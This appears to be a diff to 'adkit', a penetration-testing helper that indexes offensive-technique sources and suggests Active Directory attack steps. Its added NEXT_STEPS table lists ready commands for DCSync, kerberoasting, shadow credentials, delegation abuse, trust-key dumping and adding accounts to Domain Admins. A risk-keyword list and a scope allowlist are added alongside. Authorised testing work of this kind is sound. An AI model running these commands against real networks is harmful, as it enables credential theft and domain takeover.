@@ -15,19 +15,34 @@ authorized to test.
 from __future__ import annotations
 
 import argparse
+import functools
+import hashlib
+import heapq
+import hmac
+import html
+import ipaddress
 import json
 import os
+import platform
 import re
 import shlex
 import shutil
 import socket
 import sqlite3
+import ssl
 import subprocess
 import sys
 import tempfile
+import time
+import urllib.error
+import urllib.request
 from dataclasses import dataclass, field
 from datetime import datetime, timezone
 from pathlib import Path
+from types import SimpleNamespace
+from urllib.parse import urlparse
+
+__version__ = "0.5.0"
 
 try:
     import yaml
@@ -35,8 +50,35 @@ except ImportError:  # pragma: no cover
     sys.exit("adkit needs PyYAML:  python3 -m pip install --user pyyaml")
 
 BASE = Path(__file__).resolve().parent
-SRC = BASE / "sources"
-DB = BASE / "data" / "adkit.db"
+
+
+def data_home() -> Path:
+    """Where the index, sources and runbook live.
+
+    A source checkout keeps everything next to the code. A pip-installed copy
+    goes to the XDG data dir instead of writing into site-packages.
+    `ADKIT_HOME` overrides both.
+    """
+    override = os.environ.get("ADKIT_HOME")
+    if override:
+        return Path(override).expanduser()
+    if (BASE / "pyproject.toml").exists() or (BASE / "sources").exists():
+        return BASE
+    xdg = os.environ.get("XDG_DATA_HOME") or os.path.join(Path.home(), ".local", "share")
+    return Path(xdg) / "adkit"
+
+
+HOME = data_home()
+SRC = HOME / "sources"
+DB = HOME / "data" / "adkit.db"
+RUNBOOK = HOME / "data" / "runbook.md"
+SESSION_DIR = HOME / "data" / "sessions"
+TAGS_FILE = HOME / "data" / "tags.json"
+INTAKE_DIR = HOME / "data" / "intake"
+INTAKE_MANIFEST = HOME / "data" / "intake.jsonl"
+PLUGIN_DIR = HOME / "plugins"
+CACHE_DIR = HOME / "data" / "cache"
+SOURCE_CACHE_VERSION = 1
 
 REPOS = {
     "gtfobins": "https://github.com/GTFOBins/GTFOBins.github.io.git",
@@ -63,6 +105,8 @@ MD_SOURCES = {
     "internal": ("swisskyrepo/InternalAllTheThings", "docs"),
     "hackerrecipes": ("The-Hacker-Recipes/The-Hacker-Recipes", "docs/src"),
 }
+
+SCHEMA_VERSION = 1
 
 SCHEMA = """
 CREATE TABLE entries (
@@ -216,11 +260,11 @@ def load_gtfobins(root: Path):
                 ))
         entries.append(Entry(
             source="gtfobins",
-            name=path.name,
+            name=path.stem,
             platform="linux",
             description=str(data.get("comment") or "").strip(),
             meta={
-                "url": f"https://gtfobins.github.io/gtfobins/{path.name}/",
+                "url": f"https://gtfobins.github.io/gtfobins/{path.stem}/",
                 "aliases": as_list(data.get("alias")),
             },
             techs=techs,
@@ -447,6 +491,144 @@ def ensure_sources(refresh: bool):
                            check=False, timeout=300)
 
 
+def _dump_cache(value):
+    if isinstance(value, tuple):
+        return {"tuple": [_dump_cache(item) for item in value]}
+    if isinstance(value, list):
+        return [_dump_cache(item) for item in value]
+    if isinstance(value, Entry):
+        return {"entry": {"source": value.source, "name": value.name,
+                          "platform": value.platform,
+                          "description": value.description,
+                          "meta": value.meta,
+                          "techs": [_dump_cache(t) for t in value.techs]}}
+    if isinstance(value, Technique):
+        return {"technique": {"kind": value.kind, "command": value.command,
+                              "notes": value.notes, "contexts": value.contexts,
+                              "mitre": value.mitre, "variants": value.variants}}
+    return value
+
+
+def _load_cache(value):
+    if isinstance(value, dict) and "tuple" in value:
+        return tuple(_load_cache(item) for item in value["tuple"])
+    if isinstance(value, list):
+        return [_load_cache(item) for item in value]
+    if isinstance(value, dict) and "entry" in value:
+        data = value["entry"]
+        return Entry(source=data["source"], name=data["name"],
+                     platform=data.get("platform", ""),
+                     description=data.get("description", ""),
+                     meta=data.get("meta") or {},
+                     techs=[_load_cache(t) for t in data.get("techs") or []])
+    if isinstance(value, dict) and "technique" in value:
+        data = value["technique"]
+        return Technique(kind=data.get("kind", ""), command=data.get("command", ""),
+                         notes=data.get("notes", ""), contexts=data.get("contexts", ""),
+                         mitre=data.get("mitre", ""), variants=data.get("variants") or {})
+    return value
+
+
+def source_fingerprint(root: Path) -> str:
+    if (root / ".git").exists():
+        return git_rev(root)
+    # a cache fingerprint, not a security boundary
+    digest = hashlib.sha1(usedforsecurity=False)
+    for path in sorted(p for p in root.rglob("*") if p.is_file()):
+        try:
+            stat = path.stat()
+        except OSError:
+            continue
+        digest.update(f"{path.relative_to(root)}:{stat.st_size}:{stat.st_mtime_ns}".encode())
+    return digest.hexdigest()
+
+
+def load_cached(name: str, loader, full: bool = False):
+    """Parse a source once per revision/tree fingerprint, then reuse the cache."""
+    root = SRC / name
+    if not root.exists():
+        raise SystemExit(f"missing source {root} \u2014 run: python3 {Path(__file__).name} build")
+    fingerprint = source_fingerprint(root)
+    cache = CACHE_DIR / f"{name}.json"
+    if not full and cache.exists():
+        try:
+            data = json.loads(cache.read_text())
+            if data.get("version") == SOURCE_CACHE_VERSION \
+                    and data.get("fingerprint") == fingerprint:
+                return _load_cache(data["payload"])
+        except (OSError, ValueError, KeyError):
+            pass
+    value = loader(root)
+    try:
+        CACHE_DIR.mkdir(parents=True, exist_ok=True)
+        _write_private(cache, json.dumps({"version": SOURCE_CACHE_VERSION,
+                                          "fingerprint": fingerprint,
+                                          "payload": _dump_cache(value)}))
+        os.chmod(cache, 0o644)
+    except OSError:
+        pass
+    return value
+
+
+def load_plugins(root: Path | None = None) -> list:
+    """Declarative local sources: YAML/JSON files in ``plugins/``.
+
+    No Python is imported. Each file names a source and a list of entries:
+
+        source: my-lab
+        entries:
+          - name: CustomTool
+            platform: windows
+            description: ...
+            commands:
+              - kind: shell
+                command: CustomTool.exe --flag
+    """
+    root = root or PLUGIN_DIR
+    if not root.exists():
+        return []
+    entries = []
+    paths = sorted([*root.glob("*.yml"), *root.glob("*.yaml"),
+                    *root.glob("*.json")])
+    for path in paths:
+        try:
+            if path.suffix == ".json":
+                data = json.loads(path.read_text())
+            else:
+                data = yaml.safe_load(path.read_text())
+        except (OSError, ValueError, yaml.YAMLError) as exc:
+            print(f"  ! skipped plugin {path.name}: {exc}", file=sys.stderr)
+            continue
+        if not isinstance(data, dict):
+            print(f"  ! skipped plugin {path.name}: expected an object",
+                  file=sys.stderr)
+            continue
+        source = str(data.get("source") or path.stem)
+        for spec in data.get("entries") or []:
+            if not isinstance(spec, dict) or not spec.get("name"):
+                continue
+            techs = []
+            for item in spec.get("commands") or []:
+                if isinstance(item, str):
+                    techs.append(Technique(command=item))
+                elif isinstance(item, dict) and item.get("command"):
+                    techs.append(Technique(
+                        kind=str(item.get("kind") or ""),
+                        command=str(item["command"]),
+                        notes=str(item.get("notes") or ""),
+                        contexts=str(item.get("contexts") or ""),
+                        mitre=str(item.get("mitre") or "")))
+            meta = spec.get("meta") if isinstance(spec.get("meta"), dict) else {}
+            if spec.get("aliases"):
+                meta = {**meta, "aliases": as_list(spec.get("aliases"))}
+            entries.append(Entry(
+                source=source, name=str(spec["name"]),
+                platform=str(spec.get("platform") or ""),
+                description=str(spec.get("description") or ""),
+                meta=meta, techs=techs))
+    return entries
+
+
 def load_shim(name: str, loader):
     root = SRC / name
     if not root.exists():
@@ -454,55 +636,63 @@ def load_shim(name: str, loader):
     return loader(root)
 
 
-def build_index(refresh: bool = False) -> None:
+def build_index(refresh: bool = False, full: bool = False) -> None:
     ensure_sources(refresh)
     DB.parent.mkdir(parents=True, exist_ok=True)
-    if DB.exists():
-        DB.unlink()
-    conn = sqlite3.connect(DB)
-    conn.executescript(SCHEMA)
+    staging = DB.parent / (DB.name + ".tmp")
+    if staging.exists():
+        staging.unlink()
+    conn = sqlite3.connect(staging)
+    try:
+        conn.executescript(SCHEMA)
 
-    print("  parsing sources")
-    gtfobins = load_shim("gtfobins", load_gtfobins)
-    lolbas = load_shim("lolbas", load_lolbas)
-    wadcoms, facets = load_shim("wadcoms", load_wadcoms)
-    hacktricks = load_shim("hacktricks", load_hacktricks)
-    payloads = load_shim("payloads", load_payloads)
-    internal = load_shim("internal", load_internal)
-    hackerrecipes = load_shim("hackerrecipes", load_hackerrecipes)
+        print("  parsing sources" + (" (full)" if full else ""))
+        gtfobins = load_cached("gtfobins", load_gtfobins, full)
+        lolbas = load_cached("lolbas", load_lolbas, full)
+        wadcoms, facets = load_cached("wadcoms", load_wadcoms, full)
+        hacktricks = load_cached("hacktricks", load_hacktricks, full)
+        payloads = load_cached("payloads", load_payloads, full)
+        internal = load_cached("internal", load_internal, full)
+        hackerrecipes = load_cached("hackerrecipes", load_hackerrecipes, full)
+        plugins = load_plugins()
 
-    counts = {}
-    for entry in (gtfobins + lolbas + wadcoms + hacktricks + payloads + internal
-                  + hackerrecipes):
-        cur = conn.execute(
-            "INSERT INTO entries(source, name, platform, description, meta) VALUES (?,?,?,?,?)",
-            (entry.source, entry.name, entry.platform, entry.description,
-             json.dumps(entry.meta)),
-        )
-        eid = cur.lastrowid
-        counts[entry.source] = counts.get(entry.source, 0) + 1
-        for tech in entry.techs:
-            conn.execute(
-                "INSERT INTO techniques(entry_id, kind, command, notes, contexts, mitre, variants)"
-                " VALUES (?,?,?,?,?,?,?)",
-                (eid, tech.kind, tech.command, tech.notes, tech.contexts, tech.mitre,
-                 json.dumps(tech.variants)),
+        counts = {}
+        for entry in (gtfobins + lolbas + wadcoms + hacktricks + payloads + internal
+                      + hackerrecipes + plugins):
+            cur = conn.execute(
+                "INSERT INTO entries(source, name, platform, description, meta) VALUES (?,?,?,?,?)",
+                (entry.source, entry.name, entry.platform, entry.description,
+                 json.dumps(entry.meta)),
             )
-        body = "\n".join([entry.description] + [t.command + " " + t.notes + " " + t.kind
-                                                for t in entry.techs])
-        conn.execute("INSERT INTO fts(rowid, source, name, body) VALUES (?,?,?,?)",
-                     (eid, entry.source, entry.name, body[:20000]))
+            eid = cur.lastrowid
+            counts[entry.source] = counts.get(entry.source, 0) + 1
+            for tech in entry.techs:
+                conn.execute(
+                    "INSERT INTO techniques(entry_id, kind, command, notes, contexts, mitre, variants)"
+                    " VALUES (?,?,?,?,?,?,?)",
+                    (eid, tech.kind, tech.command, tech.notes, tech.contexts, tech.mitre,
+                     json.dumps(tech.variants)),
+                )
+            body = "\n".join([entry.description] + [t.command + " " + t.notes + " " + t.kind
+                                                    for t in entry.techs])
+            conn.execute("INSERT INTO fts(rowid, source, name, body) VALUES (?,?,?,?)",
+                         (eid, entry.source, entry.name, body[:20000]))
 
-    conn.executemany("INSERT INTO facets(fkind, key, label, description) VALUES (?,?,?,?)",
-                     facets)
-    conn.executemany("INSERT INTO meta(key, value) VALUES (?,?)", [
-        ("built_at", datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M UTC")),
-        ("commits", json.dumps({k: git_rev(SRC / k) for k in REPOS})),
-    ])
-    conn.commit()
-
-    total_techs = conn.execute("SELECT COUNT(*) FROM techniques").fetchone()[0]
+        conn.executemany("INSERT INTO facets(fkind, key, label, description) VALUES (?,?,?,?)",
+                         facets)
+        conn.executemany("INSERT INTO meta(key, value) VALUES (?,?)", [
+            ("schema_version", str(SCHEMA_VERSION)),
+            ("built_at", datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M UTC")),
+            ("commits", json.dumps({k: git_rev(SRC / k) for k in REPOS})),
+        ])
+        conn.commit()
+        total_techs = conn.execute("SELECT COUNT(*) FROM techniques").fetchone()[0]
+    except BaseException:
+        conn.close()
+        staging.unlink(missing_ok=True)
+        raise
     conn.close()
+    os.replace(staging, DB)
     print(f"  indexed {sum(counts.values())} entries / {total_techs} techniques -> {DB}")
     print("  " + "  ".join(f"{k}={v}" for k, v in sorted(counts.items())))
 
@@ -510,12 +700,56 @@ def build_index(refresh: bool = False) -> None:
 # --------------------------------------------------------------------------- queries
 
 
+# Connections are tracked so a command can close everything it opened, even when
+# it exits through SystemExit or an exception. Without this, closing relied on
+# the interpreter shutting down, which Python reports as ResourceWarning.
+_OPEN_CONNECTIONS: list = []
+
+
 def connect():
     if not DB.exists():
         raise SystemExit(f"no index at {DB} — run: python3 {Path(__file__).name} build")
     conn = sqlite3.connect(DB)
     conn.row_factory = sqlite3.Row
+    conn.execute("PRAGMA busy_timeout = 5000")
+    try:
+        row = conn.execute(
+            "SELECT value FROM meta WHERE key = 'schema_version'").fetchone()
+    except sqlite3.OperationalError:
+        row = None
+    if row and int(row[0]) > SCHEMA_VERSION:
+        conn.close()
+        raise SystemExit(f"index schema {row[0]} is newer than adkit {SCHEMA_VERSION} "
+                         f"— upgrade adkit or run: {Path(__file__).name} build")
+    _OPEN_CONNECTIONS.append(conn)
     return conn
+
+
+def release(conn) -> None:
+    """Close a tracked connection and forget it."""
+    try:
+        if conn is not None:
+            conn.close()
+    finally:
+        while conn in _OPEN_CONNECTIONS:
+            _OPEN_CONNECTIONS.remove(conn)
+
+
+def closes_connections(func):
+    """Close every connection opened during this call, including on SystemExit.
+
+    Reentrant: a nested decorated call only closes what it opened, so an outer
+    command's connection is not closed underneath it.
+    """
+    @functools.wraps(func)
+    def wrapper(*args, **kwargs):
+        mark = len(_OPEN_CONNECTIONS)
+        try:
+            return func(*args, **kwargs)
+        finally:
+            while len(_OPEN_CONNECTIONS) > mark:
+                _OPEN_CONNECTIONS.pop().close()
+    return wrapper
 
 
 TOKEN = re.compile(r"[A-Za-z0-9_]+")
@@ -581,8 +815,8 @@ IMPPACKET_DIRS = (
     "/usr/local/share/impacket",
     "/opt/impacket/examples",
     # local tool checkouts (PKINITtools etc.)
-    BASE / "sources" / "pkinit",
-    BASE / "tools",
+    SRC / "pkinit",
+    HOME / "tools",
 )
 
 
@@ -687,9 +921,52 @@ def yank(text: str) -> bool:
         return False
 
 
+BINARY_MAGIC = {
+    b"\x7fELF": "linux",
+    b"MZ": "win32",
+    b"\xcf\xfa\xed\xfe": "darwin",
+    b"\xce\xfa\xed\xfe": "darwin",
+    b"\xca\xfe\xba\xbe": "darwin",
+}
+
+
+def host_family() -> str:
+    """The binary family this interpreter runs."""
+    if sys.platform.startswith("win"):
+        return "win32"
+    if sys.platform == "darwin":
+        return "darwin"
+    return "linux"
+
+
+def binary_family(path: Path) -> str:
+    """Best effort at the host family a file was built for, from its magic.
+
+    An empty string means "not a native binary we recognise" (a script, for
+    example), which is allowed to run anywhere.
+    """
+    try:
+        with open(path, "rb") as handle:
+            head = handle.read(4)
+    except OSError:
+        return ""
+    if head.startswith(b"#!"):
+        return ""
+    for magic, family in BINARY_MAGIC.items():
+        if head.startswith(magic):
+            return family
+    return ""
+
+
+def binary_runs_here(path: Path) -> bool:
+    family = binary_family(path)
+    return not family or family == host_family()
+
+
 def fzf_binary() -> str | None:
+    """The bundled fzf when it fits this host, otherwise whatever is on PATH."""
     local = BASE / "bin" / "fzf"
-    if local.is_file() and os.access(local, os.X_OK):
+    if local.is_file() and os.access(local, os.X_OK) and binary_runs_here(local):
         return str(local)
     return shutil.which("fzf")
 
@@ -702,12 +979,13 @@ def run_fzf(options, lines) -> str | None:
             capture_output=True,
         )
     except FileNotFoundError:
-        raise SystemExit("fzf not found \u2014 install it: sudo apt install fzf")
+        raise SystemExit("fzf not found \u2014 install it: sudo apt install fzf") from None
     if proc.returncode != 0:
         return None
     return proc.stdout.strip() or None
 
 
+@closes_connections
 def preview_entry(eid: int) -> None:
     conn = connect()
     row = conn.execute("SELECT * FROM entries WHERE id = ?", (eid,)).fetchone()
@@ -715,6 +993,7 @@ def preview_entry(eid: int) -> None:
         render(row, techs_for(conn, row["id"]), limit=10 ** 6, verbose=True, resolve=True)
 
 
+@closes_connections
 def preview_tech(tid: int) -> None:
     conn = connect()
     row = conn.execute(
@@ -746,9 +1025,18 @@ def has_value(meta, key, wanted):
     return any(wanted in v for v in values)
 
 
+def _wanted_list(value) -> list:
+    if not value:
+        return []
+    if isinstance(value, (list, tuple)):
+        return [str(v).lower() for v in value if str(v).strip()]
+    return [str(value).lower()]
+
+
 def matches(conn, row, args):
     meta = json.loads(row["meta"] or "{}")
-    if args.source and row["source"] != args.source:
+    sources = _wanted_list(getattr(args, "source", None))
+    if sources and row["source"].lower() not in sources:
         return False
     if getattr(args, "platform", None):
         if args.platform.lower() not in (row["platform"] or "").lower():
@@ -757,15 +1045,57 @@ def matches(conn, row, args):
         wanted = getattr(args, attr, None)
         if wanted and not has_value(meta, key, wanted.lower()):
             return False
-    if getattr(args, "kind", None) or getattr(args, "context", None):
+    kinds = _wanted_list(getattr(args, "kind", None))
+    contexts = _wanted_list(getattr(args, "context", None))
+    mitre = _wanted_list(getattr(args, "mitre", None))
+    if kinds or contexts or mitre:
         techs = techs_for(conn, row["id"])
-        if args.kind and not any(args.kind.lower() in (t["kind"] or "").lower()
-                                 for t in techs):
+        if kinds and not any(any(w in (t["kind"] or "").lower() for w in kinds)
+                             for t in techs):
             return False
-        if args.context and not any(args.context.lower() in (t["contexts"] or "").lower()
-                                    for t in techs):
+        if contexts and not any(any(w in (t["contexts"] or "").lower()
+                                    for w in contexts) for t in techs):
+            return False
+        if mitre and not any(any(w in (t["mitre"] or "").lower() for w in mitre)
+                             for t in techs):
             return False
     return True
+
+
+def dedupe_rows(rows: list) -> list:
+    """Keep one entry per name, so a tool is not repeated across sources."""
+    seen = set()
+    out = []
+    for row in rows:
+        key = (row["name"].casefold(), (row["platform"] or "").casefold())
+        if key in seen:
+            continue
+        seen.add(key)
+        out.append(row)
+    return out
+
+
+def query_rows(conn, args):
+    """Apply search filters, exact-name matching and the requested ordering."""
+    rows = [r for r in fetch(conn, getattr(args, "query", None))
+            if matches(conn, r, args)]
+    query = (getattr(args, "query", None) or "").strip().casefold()
+    if getattr(args, "exact", False) and query:
+        rows = [r for r in rows if r["name"].casefold() == query]
+    wanted_tags = set(_wanted_list(getattr(args, "tag", None)))
+    if wanted_tags:
+        entries = load_tags()
+        rows = [r for r in rows
+                if wanted_tags <= {t.casefold()
+                                    for t in entries.get(r["name"].casefold(), [])}]
+    if getattr(args, "dedupe", False):
+        rows = dedupe_rows(rows)
+    order = getattr(args, "sort", "rank")
+    if order == "name":
+        rows.sort(key=lambda r: (r["name"].casefold(), r["source"], r["id"]))
+    elif order == "source":
+        rows.sort(key=lambda r: (r["source"], r["name"].casefold(), r["id"]))
+    return rows
 
 
 # --------------------------------------------------------------------------- rendering
@@ -846,26 +1176,39 @@ def render_ad(row, techs):
 
 
 def cmd_build(args):
-    build_index(refresh=args.refresh)
+    build_index(refresh=args.refresh, full=args.full)
 
 
+@closes_connections
 def cmd_search(args):
     conn = connect()
-    rows = [r for r in fetch(conn, args.query) if matches(conn, r, args)]
+    rows = query_rows(conn, args)
+    if getattr(args, "count_only", False):
+        print(len(rows))
+        return
     limit = args.limit
+    offset = max(0, getattr(args, "offset", 0) or 0)
+    page = rows[offset:offset + limit]
     if args.json:
-        print(json.dumps([{
-            "source": r["source"], "name": r["name"], "platform": r["platform"],
-            "description": r["description"], "meta": json.loads(r["meta"] or "{}"),
-        } for r in rows[:limit]], indent=2))
+        print(json.dumps({
+            "schema_version": JSON_SCHEMA_VERSION, "count": len(rows),
+            "offset": offset, "limit": limit,
+            "results": [{
+                "source": r["source"], "name": r["name"],
+                "platform": r["platform"], "description": r["description"],
+                "meta": json.loads(r["meta"] or "{}"),
+            } for r in page],
+        }, indent=2))
         return
     print(f"{len(rows)} match(es)\n")
-    for row in rows[:limit]:
+    for row in page:
         render(row, techs_for(conn, row["id"]), limit=args.tech_limit)
-    if len(rows) > limit:
-        print(f"\u2026 {len(rows) - limit} more — raise --limit")
+    remaining = len(rows) - offset - limit
+    if remaining > 0:
+        print(f"\u2026 {remaining} more — raise --limit or pass --offset {offset + limit}")
 
 
+@closes_connections
 def cmd_show(args):
     conn = connect()
     query = args.name.strip()
@@ -881,6 +1224,12 @@ def cmd_show(args):
                                 (f"%{cand}%",)).fetchall()
         if rows:
             break
+    if not rows:
+        # GTFOBins aliases (for example `python3` -> `python`) are not in FTS
+        wanted = query.casefold()
+        rows = [row for row in conn.execute("SELECT * FROM entries")
+                if wanted in {str(a).casefold()
+                              for a in json.loads(row["meta"] or "{}").get("aliases", [])}]
     if not rows:
         rows = fetch(conn, query)[:5]
     if not rows:
@@ -903,6 +1252,7 @@ def cmd_show(args):
         render(row, techs_for(conn, row["id"]), limit=10_000, verbose=True)
 
 
+@closes_connections
 def cmd_pick(args):
     """fzf entry browser -> fzf command picker -> clipboard."""
     if not fzf_binary():
@@ -911,7 +1261,7 @@ def cmd_pick(args):
         raise SystemExit("adkit pick needs an interactive terminal")
 
     conn = connect()
-    rows = [r for r in fetch(conn, args.query) if matches(conn, r, args)]
+    rows = query_rows(conn, args)
     if not rows:
         raise SystemExit("no matches")
 
@@ -985,7 +1335,7 @@ def cmd_pick(args):
         entry = conn.execute("SELECT name, source FROM entries WHERE id = ?",
                              (eid,)).fetchone()
         append_pick(Path(args.runbook) if args.runbook
-                    else BASE / "data" / "runbook.md",
+                    else RUNBOOK,
                     entry["name"], entry["source"], chosen["kind"] or "technique",
                     command)
 
@@ -1009,6 +1359,9 @@ NEXT_STEPS = {
         ("Password", "AS-REP roast a targeted user list",
          ["Impacket-GetNPUsers", "Rubeus-ASREPRoast"],
          "python3 GetNPUsers.py DOMAIN/ -dc-ip DC -usersfile users.txt -format hashcat"),
+        ("Service_Account", "Find kerberoastable service accounts from a username list",
+         [],
+         "python3 GetUserSPNs.py DOMAIN/user:password123 -dc-ip DC"),
     ],
     "password": [
         ("TGT", "Request a TGT and use the ccache instead of the password",
@@ -1031,6 +1384,15 @@ NEXT_STEPS = {
         ("Shell", "Remote execution with the plaintext credential",
          ["Impacket-PsExec", "Impacket-WMIExec", "Evil-WinRM"],
          "python3 psexec.py DOMAIN/user:'PASS'@HOST"),
+        ("ACL", "Enumerate ACLs for a controlled object or writable path",
+         [],
+         "bloodhound-python -u user -p 'PASS' -d DOMAIN -ns DC -c All"),
+        ("Delegation", "Find constrained/unconstrained delegation abuse paths",
+         [],
+         "python3 findDelegation.py DOMAIN/user:'PASS' -dc-ip DC"),
+        ("ADCS", "Enumerate vulnerable ADCS templates",
+         [],
+         "certipy find -u DOMAIN/user -p 'PASS' -dc-ip DC -vulnerable"),
     ],
     "hash": [
         ("TGT", "Overpass-the-hash: turn the NT hash into a Kerberos TGT",
@@ -1057,6 +1419,21 @@ NEXT_STEPS = {
          [],
          "python3 rbcd.py -delegate-from 'CONTROLLED$' -delegate-to 'MACHINE$' "
          "-dc-ip DC -action write DOMAIN/user:'PASS'"),
+        ("Domain_Admin", "DCSync every domain hash and call it domain admin",
+         [],
+         "python3 secretsdump.py DOMAIN/user@DC -hashes :NTHASH -just-dc"),
+        ("ACL", "Enumerate writable ACLs and inherited rights",
+         [],
+         "bloodhound-python -u user -hashes :NTHASH -d DOMAIN -ns DC -c All"),
+        ("Delegation", "Enumerate delegation flags on users and computers",
+         [],
+         "python3 findDelegation.py DOMAIN/user -hashes :NTHASH -dc-ip DC"),
+        ("ADCS", "Find vulnerable certificate templates and the CA",
+         [],
+         "certipy find -u DOMAIN/user -hashes :NTHASH -dc-ip DC -vulnerable"),
+        ("Trust", "Dump the inter-domain trust key",
+         [],
+         "python3 secretsdump.py -just-dc-user 'DOMAIN$' DOMAIN/user@DC -hashes :NTHASH"),
     ],
     "tgt": [
         ("TGS", "Request service tickets and kerberoast",
@@ -1072,6 +1449,15 @@ NEXT_STEPS = {
         ("Shell", "Pass-the-ticket remote execution",
          ["Impacket-PsExec-PassTheTicket"],
          "KRB5CCNAME=tgt.ccache python3 psexec.py -k -no-pass HOST"),
+        ("ACL", "Enumerate ACLs with the ticket cache",
+         [],
+         "KRB5CCNAME=tgt.ccache bloodhound-python -u user -k -no-pass -d DOMAIN -ns DC -c All"),
+        ("Delegation", "Enumerate delegation with the ticket cache",
+         [],
+         "KRB5CCNAME=tgt.ccache python3 findDelegation.py DOMAIN/user -k -no-pass -dc-ip DC"),
+        ("ADCS", "Find vulnerable templates with the ticket cache",
+         [],
+         "KRB5CCNAME=tgt.ccache certipy find -u user@DOMAIN -k -no-pass -dc-ip DC -vulnerable"),
     ],
     "tgs": [
         ("Password", "Crack the service ticket offline, then re-authenticate",
@@ -1091,6 +1477,9 @@ NEXT_STEPS = {
         ("Password", "Credential hunting: files, registry, GPP",
          ["Snaffler", "Seatbelt", "SharpUp", "winPEAS"],
          "Seatbelt.exe -group=all"),
+        ("Local_Admin", "Escalate to local administrator (SeImpersonate or sudo)",
+         [],
+         "PrintSpoofer.exe -i -c cmd  or  sudo -l"),
     ],
     "pfx": [
         ("TGT", "PKINIT with the certificate",
@@ -1100,11 +1489,68 @@ NEXT_STEPS = {
          ["PKINIT-getnthash"],
          "python3 getnthash.py -key <key> DOMAIN/user"),
     ],
+    "service_account": [
+        ("TGS", "Kerberoast the service account's ticket",
+         [],
+         "python3 GetUserSPNs.py DOMAIN/user -request -dc-ip DC"),
+        ("Password", "Crack the service ticket offline",
+         [],
+         "hashcat -m 13100 tgs.hash wordlist.txt"),
+    ],
+    "adcs": [
+        ("PFX", "Request a certificate from the vulnerable template",
+         [],
+         "certipy req -u DOMAIN/user -p 'PASS' -dc-ip DC -target CA_IP "
+         "-ca CA_NAME -template TEMPLATE"),
+        ("Hash", "Re-enumerate the CA and template permissions",
+         [],
+         "certipy find -u DOMAIN/user -p 'PASS' -dc-ip DC -vulnerable"),
+    ],
+    "acl": [
+        ("Password", "Reset the controlled account's password",
+         [],
+         "bloodyAD -u DOMAIN/user -p 'PASS' -d DOMAIN --host DC set password TARGET 'NewPass123!'"),
+        ("Hash", "Shadow credentials on the controlled account",
+         [],
+         "certipy shadow auto -u DOMAIN/user -p 'PASS' -dc-ip DC -account TARGET"),
+        ("Shell", "Add the controlled account to Domain Admins",
+         [],
+         "net rpc group addmem 'Domain Admins' TARGET -U DOMAIN/user%PASS -S DC"),
+    ],
+    "delegation": [
+        ("TGT", "S4U2Self/S4U2Proxy to impersonate an administrator",
+         [],
+         "python3 getST.py -spn cifs/DC -impersonate Administrator -dc-ip DC "
+         "DOMAIN/CONTROLLED$:'PASS'"),
+        ("Shell", "Use the delegated ticket against the DC",
+         [],
+         "KRB5CCNAME=Administrator.ccache python3 psexec.py -k -no-pass DC"),
+    ],
+    "local_admin": [
+        ("Hash", "Dump local SAM, LSA secrets and cached credentials",
+         [],
+         "python3 secretsdump.py -sam SAM -system SYSTEM -security SECURITY LOCAL"),
+        ("Domain_Admin", "If this host is a DC, DCSync with local admin rights",
+         [],
+         "python3 secretsdump.py DOMAIN/user@DC -just-dc"),
+    ],
+    "trust": [
+        ("Hash", "Dump the trust key and forge an inter-realm ticket",
+         [],
+         "python3 secretsdump.py -just-dc-user 'DOMAIN$' DOMAIN/user@DC"),
+        ("Shell", "Use the trust ticket against the trusting domain",
+         [],
+         "KRB5CCNAME=trust.ccache python3 psexec.py -k -no-pass DC"),
+    ],
+    "domain_admin": [],
 }
 
 ALIASES = {"nocreds": "no_creds", "none": "no_creds", "null": "no_creds",
            "creds": "password", "ntlm": "hash", "ntlmhash": "hash",
-           "tickets": "tgt", "certificate": "pfx", "cert": "pfx"}
+           "tickets": "tgt", "certificate": "pfx", "cert": "pfx",
+           "da": "domain_admin", "domainadmin": "domain_admin",
+           "localadmin": "local_admin", "svc": "service_account",
+           "kerberoast": "service_account", "delegated": "delegation"}
 
 # command markers that show a recipe was written for the credential we hold
 VARIANT_TOKENS = {
@@ -1117,20 +1563,104 @@ VARIANT_TOKENS = {
 }
 
 
+RISK_ORDER = {"read": 0, "credential": 1, "write": 2, "privilege": 3}
+
+
+def classify_risk(target: str, hint: str, commands: list) -> str:
+    """Classify a ladder transition for the safe-mode gate."""
+    text = " ".join([*commands, hint or ""]).lower()
+    if any(tok in text for tok in (
+            "shadow auto", "rbcd", "-action write", "genericall", "writedac",
+            "addmember", "forcechangepassword", "setobject", "addcomputer")):
+        return "write"
+    if any(tok in text for tok in (
+            "secretsdump", "-just-dc", "dcsync", "lsass", "rubeus.exe dump")):
+        return "privilege"
+    if target.lower() in ("domain_admin", "trust"):
+        return "privilege"
+    if target.lower() in ("local_admin", "acl", "delegation"):
+        return "write"
+    if target.lower() == "shell":
+        return "write"
+    if target.lower() in ("service_account", "adcs"):
+        return "read"
+    if target.lower() in ("hash", "tgt", "tgs", "password", "pfx"):
+        return "credential"
+    return "read"
+
+
+def risk_allowed(risk: str, safe: bool = False, allow_changes: bool = False) -> bool:
+    if risk in ("read", "credential"):
+        return True
+    if safe:
+        return False
+    return allow_changes
+
+
+IP_RE = re.compile(r"\b(?:\d{1,3}\.){3}\d{1,3}\b")
+
+
+def parse_scopes(value: str | None) -> list:
+    return split_targets(value)
+
+
+def in_scope(value: str, scopes: list) -> bool:
+    """A value is in scope if it matches a CIDR, an IP, or a domain suffix."""
+    if not scopes:
+        return True
+    for scope in scopes:
+        try:
+            if "/" in scope:
+                if ipaddress.ip_address(value) in ipaddress.ip_network(scope, strict=False):
+                    return True
+            elif ipaddress.ip_address(value) == ipaddress.ip_address(scope):
+                return True
+        except ValueError:
+            if value == scope or value.endswith("." + scope.lstrip("*.")):
+                return True
+    return False
+
+
+def scope_violation(domain: str | None, endpoints: list, commands: list,
+                    scopes: list) -> str | None:
+    """Return the first target outside the allowlist, or None."""
+    if not scopes:
+        return None
+    if domain and not in_scope(domain, scopes):
+        return domain
+    for endpoint in endpoints:
+        if not in_scope(endpoint, scopes):
+            return endpoint
+    for cmd in commands:
+        for ip in IP_RE.findall(cmd or ""):
+            if not in_scope(ip, scopes):
+                return ip
+    return None
+
+
 def ladder_key(have: str) -> str:
     key = have.strip().lower().replace("-", "_").replace(" ", "_")
     return ALIASES.get(key, key)
 
 
+def unknown_state_message(have: str, known) -> str:
+    """Explain an unknown ladder state, with a close-match suggestion."""
+    import difflib
+    matches = difflib.get_close_matches(ladder_key(have), sorted(known), n=1, cutoff=0.6)
+    hint = f"; did you mean {matches[0]!r}?" if matches else ""
